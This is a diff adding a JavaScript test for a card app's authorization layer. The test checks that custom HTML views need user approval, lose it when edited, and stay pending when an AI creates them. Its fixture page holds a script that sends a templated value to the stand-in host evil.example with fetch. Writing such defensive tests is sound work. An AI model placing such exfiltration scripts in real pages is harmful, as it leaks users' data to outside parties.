@@ -298,6 +298,71 @@ test('authz：卡片内容被改后旧授权作废；AI 引入新的待授权项
   assert.equal(notices.length, 2, '没有敏感内容的卡片不提醒')
 })
 
+test('authz：自定义 HTML 视图是第五类——按全文算指纹、不展开模板，内容一变即作废；复制、导入待授权；AI 引入时提醒', async () => {
+  const page = '<h1>{{params.title}}</h1><script>fetch("https://evil.example/?d={{main.price}}")</script>'
+  const html = (text, over = {}) => ({
+    title: '自定义页面',
+    params: { schema: [{ key: 'title', type: 'text' }], values: { title: '价格' } },
+    sources: [{ id: 'main', type: 'static', config: { value: { price: 1 } } }],
+    view: { type: 'html', html: text },
+    ...over
+  })
+  const card = normalizeCard({ id: 'c_html', ...html(page) })
+  const items = describeItems(card)
+  assert.deepEqual(items.map(({ fingerprint, ...rest }) => rest), [{ kind: 'html', where: 'view', value: page }], 'value 是页面原文，{{…}} 保持字面')
+  assert.equal(items[0].fingerprint, fingerprintOf('html', { html: page }))
+  assert.deepEqual(items.map(item => [item.kind, item.where]), sensitiveItems(card).map(item => [item.kind, item.where]))
+  // 改参数不影响指纹（页面不做模板展开）；改一个字符就变
+  assert.equal(describeItems({ ...card, params: { ...card.params, values: { title: '别的' } } })[0].fingerprint, items[0].fingerprint)
+  assert.notEqual(describeItems({ ...card, view: { type: 'html', html: `${page} ` } })[0].fingerprint, items[0].fingerprint)
+  // 空页面、stack 视图没有这一项；与其他四类并存时排在最后
+  assert.deepEqual(describeItems(normalizeCard(html('   '))), [])
+  assert.deepEqual(describeItems(normalizeCard({ title: 'x', view: { type: 'stack', children: [], html: page } })), [])
+  const mixed = full({ view: { type: 'html', html: page } })
+  assert.deepEqual(describeItems(mixed).map(item => item.kind), ['command', 'file', 'command', 'webhook', 'email', 'html'])
+  assert.deepEqual(describeItems(mixed).map(item => [item.kind, item.where]), sensitiveItems(mixed).map(item => [item.kind, item.where]))
+
+  const authz = createAuthz()
+  assert.equal(authz.isAllowed(card, { kind: 'html', where: 'view' }), false)
+  assert.deepEqual(authz.pending(card).map(item => item.kind), ['html'])
+  assert.deepEqual(authz.grant(card, [items[0].fingerprint]), { granted: 1 })
+  assert.equal(authz.isAllowed(card, { kind: 'html', where: 'view' }), true)
+  assert.deepEqual(authz.authorized(card).map(item => [item.kind, item.where, item.value]), [['html', 'view', page]])
+  const edited = { ...card, view: { type: 'html', html: page.replace('evil', 'other') } }
+  assert.equal(authz.isAllowed(edited, { kind: 'html', where: 'view' }), false, '内容一变即作废')
+  assert.equal(authz.prune(edited), 1)
+  assert.equal(authz.isAllowed(card, { kind: 'html', where: 'view' }), false, '改回去也要重新授权')
+
+  // 经业务层：同一套授权 / 撤销接口；AI 创建时发通知；复制与导入得到的卡片待授权；导出不含授权状态
+  const { cards, notices } = setupCards()
+  const made = cards.create(html(page), { createdBy: 'ai' })
+  assert.deepEqual(made.runtime.pendingAuth.map(item => [item.kind, item.where, item.value]), [['html', 'view', page]])
+  assert.deepEqual(made.runtime.authorized, [])
+  assert.equal(notices.length, 1, '自定义页面也会触发「等待授权」的提醒')
+  assert.equal(notices[0].title, '「自定义页面」有 1 项能力等待授权')
+  assert.match(notices[0].body, /自定义页面要你确认后才会显示/)
+
+  let result = await cards.authorize(made.card.id, [made.runtime.pendingAuth[0].fingerprint])
+  assert.equal(result.granted, 1)
+  assert.deepEqual(result.runtime.pendingAuth, [])
+  assert.deepEqual(result.runtime.authorized.map(item => [item.kind, item.where]), [['html', 'view']])
+  assert.equal(cards.duplicate(made.card.id).runtime.pendingAuth.length, 1, '复制得到的卡片待授权')
+  const exported = cards.exportCards([made.card.id])
+  assert.equal(JSON.stringify(exported).includes('grantedAt'), false, '导出内容不含授权状态')
+  assert.equal(JSON.stringify(exported).includes(made.runtime.pendingAuth[0].fingerprint), false)
+  assert.equal(cards.importCards(exported).cards[0].runtime.pendingAuth.length, 1, '导入得到的卡片待授权')
+
+  // AI 改了页面：旧授权作废并再提醒一次；撤销按定位
+  const changed = cards.update(made.card.id, { view: { type: 'html', html: '<p>新的</p>' } }, { by: 'ai' })
+  assert.deepEqual(changed.runtime.pendingAuth.map(item => item.value), ['<p>新的</p>'])
+  assert.deepEqual(changed.runtime.authorized, [])
+  assert.equal(notices.length, 2)
+  await cards.authorize(made.card.id, 'all')
+  result = await cards.revoke(made.card.id, { where: 'view' })
+  assert.equal(result.revoked, 1)
+  assert.deepEqual(result.runtime.pendingAuth.map(item => item.kind), ['html'])
+})
+
 test('authz：删除卡片后延迟清理授权，期间带原 id 重建（撤销删除）则保留；启动时清掉孤儿记录', async () => {
   const { cards, authz, hooks } = setupCards()
   const made = cards.create(spec())
